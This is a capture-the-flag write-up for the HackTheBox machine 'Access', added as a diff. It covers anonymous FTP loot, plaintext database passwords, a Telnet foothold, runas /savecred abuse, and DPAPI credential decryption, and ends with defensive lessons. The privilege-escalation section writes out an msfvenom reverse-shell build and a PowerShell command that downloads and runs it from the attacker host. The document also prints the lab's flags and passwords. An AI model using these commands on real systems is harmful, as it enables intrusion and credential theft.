@@ -1,0 +1,648 @@
+---
+title: Access
+description: Anonymous FTP hands over a backup database and an archived email that together open a Telnet shell, and a Public-desktop shortcut's saved Administrator credential finishes the box as root.
+os: Windows
+environment: Standalone
+difficulty: Easy
+principle: "A stored credential is a reusable credential."
+---
+
+import Toggle from '@components/Toggle.astro';
+import Callout from '@components/Callout.astro';
+import FlagCapture from '@components/FlagCapture.astro';
+import AttackPath from '@components/AttackPath.astro';
+import SourceLine from '@components/SourceLine.astro';
+
+> An old Windows server that keeps its passwords close to hand: in a backup anyone can download, in an archived mail, and in the Windows credential store itself.
+
+## Recon
+
+> A box named Access, which is exactly what I came here for. The ports should tell me which door it sits behind.
+
+First, confirm the host is actually up.
+
+<Toggle label="Host reachability <code>ping</code>">
+
+```bash frame="code" title="Bash" {4}
+┌──(Idan@Kali)-[~/Access]
+└─> ping 10.129.108.162
+PING 10.129.108.162 (10.129.108.162) 56(84) bytes of data.
+64 bytes from 10.129.108.162: icmp_seq=1 ttl=127 time=76.8 ms
+64 bytes from 10.129.108.162: icmp_seq=2 ttl=127 time=74.8 ms
+64 bytes from 10.129.108.162: icmp_seq=3 ttl=127 time=74.0 ms
+64 bytes from 10.129.108.162: icmp_seq=4 ttl=127 time=78.8 ms
+--- 10.129.108.162 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 3015ms
+rtt min/avg/max/mdev = 74.038/76.131/78.809/1.851 ms
+```
+
+</Toggle>
+
+Before any port has answered, the `ttl=127` hints at the OS: Windows starts its packets at 128, and one hop on the way back has taken one off. The scan will say what is listening.
+
+<Toggle label="Service & version enumeration <code>nmap</code>">
+
+```bash frame="code" title="Bash" {11,20}
+┌──(Idan@Kali)-[~/Access]
+└─> nmap -sC -sV -p-  10.129.108.162
+Starting Nmap 7.98 ( https://nmap.org )
+Nmap scan report for 10.129.108.162
+Host is up (0.075s latency).
+Not shown: 65532 filtered tcp ports (no-response)
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     Microsoft ftpd
+| ftp-syst: 
+|_  SYST: Windows_NT
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+|_Can't get directory listing: PASV failed: 425 Cannot open data connection.
+23/tcp open  telnet  Microsoft Windows XP telnetd
+| telnet-ntlm-info: 
+|   Target_Name: ACCESS
+|   NetBIOS_Domain_Name: ACCESS
+|   NetBIOS_Computer_Name: ACCESS
+|   DNS_Domain_Name: ACCESS
+|   DNS_Computer_Name: ACCESS
+|_  Product_Version: 6.1.7600
+80/tcp open  http    Microsoft IIS httpd 7.5
+|_http-server-header: Microsoft-IIS/7.5
+| http-methods: 
+|_  Potentially risky methods: TRACE
+|_http-title: MegaCorp
+Service Info: OSs: Windows, Windows XP; CPE: cpe:/o:microsoft:windows, cpe:/o:microsoft:windows_xp
+
+Host script results:
+|_clock-skew: 5s
+```
+
+</Toggle>
+
+Three ports, and the FTP line carries the opening: anonymous login is allowed. The scan labels the Telnet service Windows XP, but `Product_Version: 6.1.7600` is Windows 7 or Server 2008 R2 underneath.
+
+An aggressive `-A` scan adds nothing the service sweep and the ping have not already answered. These are the three services exposed over TCP. Whether one of them holds the way in remains to be seen.
+
+<Callout type="recon">
+
+- 21/tcp : FTP, Microsoft ftpd, anonymous login allowed
+- 23/tcp : Telnet, Microsoft telnetd
+- 80/tcp : HTTP, Microsoft IIS 7.5, serving a MegaCorp page
+
+Telnet wants a credential I do not have. The web and anonymous FTP are open to anyone, so they are where I start.
+
+</Callout>
+
+---
+
+## Web and FTP Enumeration
+
+> The MegaCorp page is the obvious place to look, and anonymous FTP is the quiet one. I try the page first, but I expect more from a login nobody bothered to lock.
+
+First, map the hostname so `access.htb` resolves:
+
+```bash frame="code" title="Bash"
+┌──(Idan@Kali)-[~/Access]
+└─> sudo nano /etc/hosts
+# Add the following line
+10.129.108.162   access.htb
+```
+
+With the name mapped, `access.htb` loads. It is a single static page: a LON-MC6 heading, a photo of a server rack, and nothing to type into.
+
+![The access.htb web root: a MegaCorp page headed LON-MC6 showing a photo of a server rack, with no form, link, or login](../../../../assets/hackthebox/easy/access/access-1.png)
+*One page, one image, no input anywhere on it. Port 80 is a billboard.*
+
+Port 21 answered the scan with an anonymous login, and a Windows FTP root tends to hold whatever someone backed up there.
+
+<Toggle label="Anonymous login and file retrieval <code>ftp</code>">
+
+```bash frame="code" title="Bash" {14,15,35}
+┌──(Idan@Kali)-[~/Access]
+└─> ftp anonymous@10.129.108.162
+Connected to 10.129.108.162.
+220 Microsoft FTP Service
+331 Anonymous access allowed, send identity (e-mail name) as password.
+Password: 
+230 User logged in.
+Remote system type is Windows_NT.
+ftp> passive
+Passive mode: off; fallback to active mode: off.
+ftp> ls
+200 EPRT command successful.
+125 Data connection already open; Transfer starting.
+08-23-18  08:16PM       <DIR>          Backups
+08-24-18  09:00PM       <DIR>          Engineer
+226 Transfer complete.
+ftp> cd Backups
+250 CWD command successful.
+ftp> binary
+200 Type set to I.
+ftp> get backup.mdb
+local: backup.mdb remote: backup.mdb
+200 EPRT command successful.
+125 Data connection already open; Transfer starting.
+100% |****************************************************************************************************************|  5520 KiB  801.89 KiB/s    00:00 ETA
+226 Transfer complete.
+5652480 bytes received in 00:06 (801.85 KiB/s)
+ftp> cd ..
+250 CWD command successful.
+ftp> cd Engineer
+250 CWD command successful.
+ftp> ls
+200 EPRT command successful.
+125 Data connection already open; Transfer starting.
+08-24-18  12:16AM                10870 Access Control.zip
+226 Transfer complete.
+ftp> binary
+200 Type set to I.
+ftp> get Access\ Control.zip
+local: Access Control.zip remote: Access Control.zip
+200 EPRT command successful.
+125 Data connection already open; Transfer starting.
+100% |****************************************************************************************************************| 10870       47.07 KiB/s    00:00 ETA
+226 Transfer complete.
+10870 bytes received in 00:00 (47.03 KiB/s)
+ftp> exit
+221 Goodbye.
+```
+
+</Toggle>
+
+Both directories open to the anonymous session, and both give up a file. Before extracting the archive, I list what is inside it.
+
+<Toggle label="Listing the archive <code>7z</code>">
+
+```bash frame="code" title="Bash" {26}
+┌──(Idan@Kali)-[~/Access]
+└─> 7z l -slt "Access Control.zip"
+
+7-Zip 25.01 (x64) : Copyright (c) 1999-2025 Igor Pavlov : 2025-08-03
+ 64-bit locale=en_US.UTF-8 Threads:3 OPEN_MAX:1024, ASM
+
+Scanning the drive for archives:
+1 file, 10870 bytes (11 KiB)
+
+Listing archive: Access Control.zip
+
+--
+Path = Access Control.zip
+Type = zip
+Physical Size = 10870
+
+----------
+Path = Access Control.pst
+Folder = -
+Size = 271360
+Packed Size = 10678
+Modified = 2018-08-23 19:13:52.2570000
+Created = 2018-08-23 18:44:57.8680000
+Accessed = 2018-08-23 18:44:57.9620000
+Attributes = A
+Encrypted = +
+Comment =
+CRC = 1D60603C
+Method = AES-256 Deflate:Maximum
+Characteristics = NTFS WzAES : Encrypt
+Host OS = FAT
+Version = 20
+Volume Index = 0
+Offset = 0
+```
+
+</Toggle>
+
+<Callout type="intel">
+
+- Anonymous FTP exposes two shares, `Backups` and `Engineer`, readable to anyone.
+- The `Backups` share holds `backup.mdb`, a Microsoft Access database of about 5.5 MB.
+- The `Engineer` share holds `Access Control.zip`, which is encrypted, and I have no password for it.
+
+The database opens without one, so it goes first.
+
+</Callout>
+
+---
+
+## Foothold: Leaked Credentials to a Telnet Shell
+
+> An encrypted ZIP archive and a backup database, sitting side by side, look like a lock and its key. If the backup kept any passwords, one of them should open the archive.
+
+Neither file is a way onto the box by itself. Telnet still wants a credential, and so far these two files are the only lead I have on where to find one.
+
+### From the Backup to the Mailbox
+
+A `.mdb` is a Microsoft Access database. To read it on Linux, I use DBeaver, a database management tool that can open one. I load `backup.mdb` and start reading tables.
+
+![DBeaver with backup.mdb open, its table list filled with acc_ access-control tables](../../../../assets/hackthebox/easy/access/access-2.png)
+*The backup is an access-control system, dozens of tables for doors, readers and schedules.*
+
+Most of those tables describe hardware. One, `auth_user`, describes people, and it is the one with a password column.
+
+![The auth_user table in DBeaver: three rows, admin, engineer and backup_admin, each with a plaintext password value](../../../../assets/hackthebox/easy/access/access-3.png)
+*Three accounts with their passwords stored in the clear, read straight out of the backup.*
+
+<Callout type="loot">
+
+- `admin` : `admin`
+- `engineer` : `access4u@security`
+- `backup_admin` : `admin`
+
+</Callout>
+
+Three passwords, and the archive came out of a directory named `Engineer`. That pairing is the one to try first.
+
+<Toggle label="Extracting the archive <code>7z</code>">
+
+```bash frame="code" title="Bash" {18}
+┌──(Idan@Kali)-[~/Access]
+└─> 7z x Access\ Control.zip
+
+7-Zip 25.01 (x64) : Copyright (c) 1999-2025 Igor Pavlov : 2025-08-03
+ 64-bit locale=en_US.UTF-8 Threads:3 OPEN_MAX:1024, ASM
+
+Scanning the drive for archives:
+1 file, 10870 bytes (11 KiB)
+
+Extracting archive: Access Control.zip
+--
+Path = Access Control.zip
+Type = zip
+Physical Size = 10870
+
+    
+Enter password (will not be echoed):
+Everything is Ok
+
+Size:       271360
+Compressed: 10870
+```
+
+</Toggle>
+
+The `engineer` password opens it, and what comes out is one file, `Access Control.pst`: an Outlook mailbox.
+
+I use `readpst` on the command line to extract the mailbox into emails I can inspect.
+
+<Toggle label="Converting the mailbox to HTML <code>readpst</code>">
+
+```bash frame="code" title="Bash" {22}
+┌──(Idan@Kali)-[~/Access]
+└─> mkdir pst_out
+
+┌──(Idan@Kali)-[~/Access]
+└─> readpst -D -M -o pst_out Access\ Control.pst
+Opening PST file and indexes...
+Processing Folder "Deleted Items"
+        "Access Control" - 2 items done, 0 items skipped.
+
+┌──(Idan@Kali)-[~/Access]
+└─> cd pst_out
+
+┌──(Idan@Kali)-[~/Access/pst_out]
+└─> cd Access\ Control
+
+┌──(Idan@Kali)-[~/Access/pst_out/Access Control]
+└─> ls
+2
+
+┌──(Idan@Kali)-[~/Access/pst_out/Access Control]
+└─> file 2
+2: HTML document, Unicode text, UTF-8 text, with very long lines (516)
+```
+
+</Toggle>
+
+The folder holds one message, and I open it.
+
+```text frame="code" title="Text" {3}
+Hi there,
+
+The password for the “security” account has been changed to 4Cc3ssC0ntr0ller.  Please ensure this is passed on to your engineers.
+
+Regards,
+
+John
+```
+
+John never says where that account logs in.
+
+<Callout type="loot">
+
+- `security` : `4Cc3ssC0ntr0ller` (from the recovered email)
+
+</Callout>
+
+### A Shell over Telnet
+
+Telnet is open on port 23, and `security` is a local account name. I have the password now, so I try it.
+
+<Toggle label="Authenticating over Telnet <code>telnet</code>">
+
+```bash frame="code" title="Bash" {13}
+┌──(Idan@Kali)-[~/Access]
+└─> telnet 10.129.108.162 23 --user=security
+Trying 10.129.108.162...
+Connected to 10.129.108.162.
+Escape character is '^]'.
+Welcome to Microsoft Telnet Service 
+
+password: 
+
+*===============================================================
+Microsoft Telnet Server.
+*===============================================================
+C:\Users\security>
+```
+
+</Toggle>
+
+The password is accepted, and I land in a plain `cmd` shell as `security`. First, I check which groups the account is in.
+
+<Toggle label="Checking the account's groups <code>net</code>">
+
+```bash frame="code" title="CMD" {24,36}
+C:\Users\security>net user security
+User name                    security
+Full Name                    security
+Comment
+User's comment
+Country code                 000 (System Default)
+Account active               Yes
+Account expires              Never
+
+Password last set            8/22/2018 9:14:57 PM
+Password expires             Never
+Password changeable          8/22/2018 9:14:57 PM
+Password required            Yes
+User may change password     No
+
+Workstations allowed         All
+Logon script
+User profile
+Home directory
+Last logon                   ...
+
+Logon hours allowed          All
+
+Local Group Memberships      *TelnetClients        *Users
+Global Group memberships     *None
+The command completed successfully.
+
+
+C:\Users\security>net localgroup TelnetClients
+Alias name     TelnetClients
+Comment
+
+Members
+
+-------------------------------------------------------------------------------
+security
+The command completed successfully.
+```
+
+</Toggle>
+
+The account is the only member of TelnetClients, and that group is why Telnet let me in. The user flag is one directory over.
+
+<Toggle label="Reading the user flag <code>type</code>">
+
+```bash frame="code" title="CMD"
+C:\Users\security>cd Desktop
+
+C:\Users\security\Desktop>type user.txt
+<user flag>
+```
+
+</Toggle>
+
+### <span class="task-title">User Flag</span>
+
+<FlagCapture type="user" flag="54a8b3d48e43c2f10e45c4e998c6eb07" />
+
+---
+
+## Privilege Escalation
+
+> An account named security got a new password meant for the engineers, so they probably all share it. I bet it can do more than its two groups let on.
+
+Administrator is where I want to be, so I go looking for anything `security` can reach that points the way there.
+
+### A Shortcut and a Saved Credential
+
+With the user flag read, I head into `C:\Users` to see what other accounts are waiting there.
+
+<Toggle label="Enumerating the other profiles <code>dir</code>">
+
+```bash frame="code" title="CMD" {22}
+C:\Users\security\Desktop>cd ..
+C:\Users\security>cd ..
+
+C:\Users>dir
+ Volume in drive C has no label.
+ Volume Serial Number is 8164-DB5F
+Directory of C:\Users
+08/21/2018  10:31 PM    <DIR>          .
+08/21/2018  10:31 PM    <DIR>          ..
+08/23/2018  11:46 PM    <DIR>          Administrator
+07/14/2009  04:57 AM    <DIR>          Public
+08/23/2018  10:52 PM    <DIR>          security
+               0 File(s)              0 bytes
+               5 Dir(s)   3,346,509,824 bytes free
+
+C:\Users>cd Public
+
+C:\Users\Public>dir Desktop
+ Volume in drive C has no label.
+ Volume Serial Number is 8164-DB5F
+Directory of C:\Users\Public\Desktop
+08/22/2018  09:18 PM             1,870 ZKAccess3.5 Security System.lnk
+               1 File(s)          1,870 bytes
+               0 Dir(s)   3,346,509,824 bytes free
+```
+
+</Toggle>
+
+An Administrator profile, a Public one dated 2009, and one shortcut sitting on the shared desktop. A `.lnk` records exactly what it launches, so I copy it back to Kali and read it.
+
+<Toggle label="Reading the shortcut's target <code>exiftool</code>">
+
+```bash frame="code" title="Bash"
+# Share a directory over SMB
+┌──(Idan@Kali)-[~/Access]
+└─> impacket-smbserver share .
+
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies
+```
+
+```bash frame="code" title="CMD"
+# The telnet shell, now on the Public desktop: copy the shortcut
+C:\Users\Public\Desktop>copy "ZKAccess3.5 Security System.lnk" \\10.10.14.93\share\
+        1 file(s) copied.
+```
+
+```bash frame="code" title="Bash" {10,13}
+┌──(Idan@Kali)-[~/Access]
+└─> exiftool ZKAccess3.5\ Security\ System.lnk
+# Focusing on the fields that show what the shortcut launches
+File Name                       : ZKAccess3.5 Security System.lnk
+File Size                       : 1870 bytes
+File Type                       : LNK
+Create Date                     : 2009:07:13 19:25:32-04:00
+Target File Size                : 20480
+Target File DOS Name            : runas.exe
+Local Base Path                 : C:\Windows\System32\runas.exe
+Relative Path                   : ..\..\..\Windows\System32\runas.exe
+Working Directory               : C:\ZKTeco\ZKAccess3.5
+Command Line Arguments          : /user:ACCESS\Administrator /savecred "C:\ZKTeco\ZKAccess3.5\Access.exe"
+Machine ID                      : access
+```
+
+</Toggle>
+
+The shortcut is a launcher for `runas.exe`, and its arguments are the whole story.
+
+<Callout type="vuln">
+
+The arguments launch ZKAccess as `ACCESS\Administrator` with `/savecred`, which tells `runas` to use saved credentials instead of asking for a password.
+
+<SourceLine href="https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-r2-and-2012/cc771525(v=ws.11)" from="Microsoft's runas reference" />
+
+Nothing is saved until the password is typed once, and then only for the user who typed it. From then on, the flag lets that user run anything as Administrator, with no prompt.
+
+</Callout>
+
+If that password really is saved, Windows will admit to holding it. It would live in Credential Manager, and `cmdkey /list` shows the entries stored there for the current user.
+
+<Toggle label="Listing stored credentials <code>cmdkey /list</code>">
+
+```bash frame="code" title="CMD" {4}
+C:\Users\Public\Desktop>cmdkey /list
+
+Currently stored credentials:
+    Target: Domain:interactive=ACCESS\Administrator
+																				Type: Domain Password
+    User: ACCESS\Administrator
+```
+
+</Toggle>
+
+There it is: an interactive password for `ACCESS\Administrator`, saved and waiting for whoever is sitting in this session.
+
+### Saved Credential Abuse to Administrator
+
+The plan is three moves: build a reverse shell, serve it over HTTP, and have the box fetch and run it as Administrator.
+
+<Toggle label="Payload and listener <code>msfvenom</code>">
+
+```bash frame="code" title="Bash"
+# Terminal 1 (Kali): build the payload and serve it
+┌──(Idan@Kali)-[~/Access]
+└─> msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.93 LPORT=8877 -f exe > reverse.exe
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 460 bytes
+Final size of exe file: 7680 bytes
+
+┌──(Idan@Kali)-[~/Access]
+└─> python -m http.server
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+```
+
+```bash frame="code" title="Bash"
+# Terminal 2 (Kali): catch the callback
+┌──(Idan@Kali)-[~/Access]
+└─> penelope -p 8877
+```
+
+</Toggle>
+
+With the listener up, I switch back to the Telnet shell on the box.
+
+```bash frame="code" title="CMD"
+C:\Users\Public\Desktop> runas /user:ACCESS\Administrator /savecred "powershell -c (New-Object Net.WebClient).DownloadFile('http://10.10.14.93:8000/reverse.exe','C:\temp\r.exe');Start-Process C:\temp\r.exe"
+```
+
+The download runs as Administrator, and a new session lands in the listener.
+
+<Toggle label="Confirming Administrator and reading the root flag <code>whoami</code>">
+
+```bash frame="code" title="CMD" {5}
+# Back in terminal 2:
+[+] Got reverse shell from ACCESS~10.129.108.162-Microsoft_Windows_Server_2008_R2_Standard_-x64-based_PC 😍 Assigned SessionID <2>
+──────────────────────────────────────────────────────────────────────────────
+C:\Windows\system32>whoami
+access\administrator
+C:\Windows\system32>cd C:\Users\Administrator\Desktop
+C:\Users\Administrator\Desktop>type root.txt
+<root flag>
+```
+
+</Toggle>
+
+### <span class="task-title">Root Flag</span>
+
+<FlagCapture type="root" flag="168ac26db302d9b91703c88889be8cca" />
+
+---
+
+## Bonus: Recovering the Administrator Password
+
+The `runas /savecred` command spent Administrator's password without ever showing it to me. That is the loose thread. The credential is still on disk, DPAPI-encrypted, waiting to be read back out in the clear.
+
+Windows seals a stored credential with DPAPI. The blob lives under the `security` account's profile, encrypted with a masterkey. The masterkey is unlocked by a key derived from the `security` password, which I already have.
+
+With that password, and the credential and masterkey folders copied off the box over SMB, the rest happens on Kali. Mimikatz is a credential tool for Windows. A Python version of it, `pypykatz`, walks the chain: prekey, then masterkey, then the credential.
+
+<Toggle label="Decrypting the DPAPI credential <code>pypykatz</code>">
+
+```bash frame="code" title="Bash" {13}
+┌──(Idan@Kali)-[~/Access/Crack]
+└─> pypykatz dpapi prekey password S-1-5-21-953262931-566350628-63446256-1001 4Cc3ssC0ntr0ller -o prekeys.json
+
+┌──(Idan@Kali)-[~/Access/Crack]
+└─> pypykatz dpapi masterkey security_protect/S-1-5-21-953262931-566350628-63446256-1001/0792c32e-48a5-4fe3-8b43-d93d64590580 prekeys.json -o mastery_key.json
+
+┌──(Idan@Kali)-[~/Access/Crack]
+└─> pypykatz dpapi credential mastery_key.json security_Credentials/51AB168BE4BDB3A603DADE4F8CA81290
+type : DOMAIN_PASSWORD (2)
+last_written : 131794463295307951
+target : Domain:interactive=ACCESS\Administrator
+username : ACCESS\Administrator
+unknown4 : 55Acc3ssS3cur1ty@megacorp
+```
+
+</Toggle>
+
+DPAPI guards a credential by who encrypted it, not by whose name is inside. The name inside was Administrator, but the key belonged to `security`, so `security` could read the password straight back out.
+
+---
+
+## Summary
+
+The whole path in one breath: anonymous FTP gives up an access-control backup database and an engineer's password-protected archive. The database keeps its accounts in the clear, and the `engineer` password opens the archive. Inside is a mailbox, and one message in it discloses the `security` account's reset password. Telnet on port 23 turns that password into a shell and the user flag. On the Public desktop, a ZKAccess shortcut launches `runas /savecred` as Administrator, and `cmdkey /list` shows that credential saved in Credential Manager. The shortcut's command spends it to launch a reverse shell as Administrator, and the root flag.
+
+<AttackPath
+  title="Attack Path · access.htb"
+  nodes={[
+    { kind: 'Service', name: 'Anonymous FTP', detail: [ { k: 'role', v: '<code>21/tcp</code>, anonymous login allowed' }, { k: 'gain', v: '<code>backup.mdb</code> and <code>Access Control.zip</code>' } ] },
+    { kind: 'Database', name: 'auth_user', edge: '<b>database backup</b>', detail: [ { k: 'gain', v: '<code>engineer</code> : <code>access4u@security</code>, the archive\'s password' } ] },
+    { kind: 'User', name: 'security', edge: 'password in an <b>archived email</b>', detail: [ { k: 'how', v: 'a <code>.pst</code> turns up credentials for <code>security</code> : <code>4Cc3ssC0ntr0ller</code>' }, { k: 'gain', v: 'Telnet on port 23' }, { k: 'flag', v: '<code>user.txt</code>' } ] },
+    { kind: 'Shortcut', name: 'Public desktop .lnk', edge: '<b>/savecred</b> exposure', detail: [ { k: 'gain', v: '<code>cmdkey /list</code> shows the stored credential' } ] },
+    { kind: 'Root', name: 'Administrator', edge: '<b>runas /savecred</b>', detail: [ { k: 'how', v: '<code>runas /savecred</code> runs a reverse shell' }, { k: 'flag', v: '<code>root.txt</code>' } ] },
+  ]}
+/>
+
+---
+
+## Reflection
+
+Three lessons, one per stage of the chain:
+
+1. **Anonymous FTP over a backup share is a credential dump.** The `Backups` directory answered an anonymous login with a database of about 5.5 MB, and that database kept its application accounts, passwords and all, in plain columns. Read access to a backup is read access to everything that was backed up.
+2. **A password mailed in plaintext outlives the email.** The `security` reset sat in a mailbox inside an archive that anyone past the first credential could open. A secret sent in the clear survives wherever that mail comes to rest.
+3. **runas /savecred turns a one-time convenience into a standing key.** Saving Administrator's password so a shortcut could launch a tool left it reusable by every process the low-privileged user can start. A saved credential is one that anyone in that session can spend.
+
+<Callout type="defense">
+
+Turn off anonymous FTP, or at least keep backups out of a share that allows it, so a database full of credentials is not a free download. Stop storing application passwords in plaintext, and stop mailing a reset in the clear. Above all, never save an Administrator credential with `/savecred` where a lower-privileged account can reach it: run the tool under its own limited account, or require the password each time. Any one of these breaks the chain.
+
+</Callout>
